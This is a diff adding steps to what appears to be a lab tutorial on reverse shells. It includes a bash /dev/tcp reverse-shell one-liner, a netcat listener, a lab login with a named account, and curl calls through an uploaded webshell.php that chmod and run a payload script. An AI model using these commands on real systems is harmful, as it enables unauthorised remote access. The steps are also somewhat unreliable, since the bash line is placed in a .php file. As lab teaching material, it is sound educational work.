@@ -33,4 +33,20 @@ We need to know how to take advantage of our shells. No matter where we upload t
 nc -nvlp 4449
 ```
 `nvlp` is for netcat to not resolve specific domain names, activating verbose printing, listening and doing so on a specific port. We used 4449.
+Login to rocky with cyber.local credentials `dylan.pallatroni@cyber.local@10.0.17.200`
 
+Once logged in, make sure you have another terminal open with the netcat command listening. Run `/bin/bash -i >& /dev/tcp/10.0.17.XXX/4449 -0>&1` but replace `XXX` with the last numbers in your IP address. Once you run this command you should be reversed connected in from the other terminal.
+
+## Script
+Create this script below in a `.php` file.
+```
+/bin/bash -i >& /dev/tcp/10.0.17.XXX/4449 -0>&1
+```
+This allows us to use bash, so we can echo it locally and upload it to a vulnerable server. We should also give it all permissions with `chmod 777`.
+`curl http://10.0.5.25/upload/webshell.php?cmd=chmod+777+./myscriptfile.php`
+
+Afterwards you can run your script:
+`curl http://10.0.5.25/upload/webshell.php?cmd=./myscriptfile.php`
+
+Make sure you have a netcat running in another terminal listening for port 4449:
+<img width="463" height="147" alt="image" src="https://github.com/user-attachments/assets/2c921c0e-021f-447f-9b19-40ae4b903ef0" />
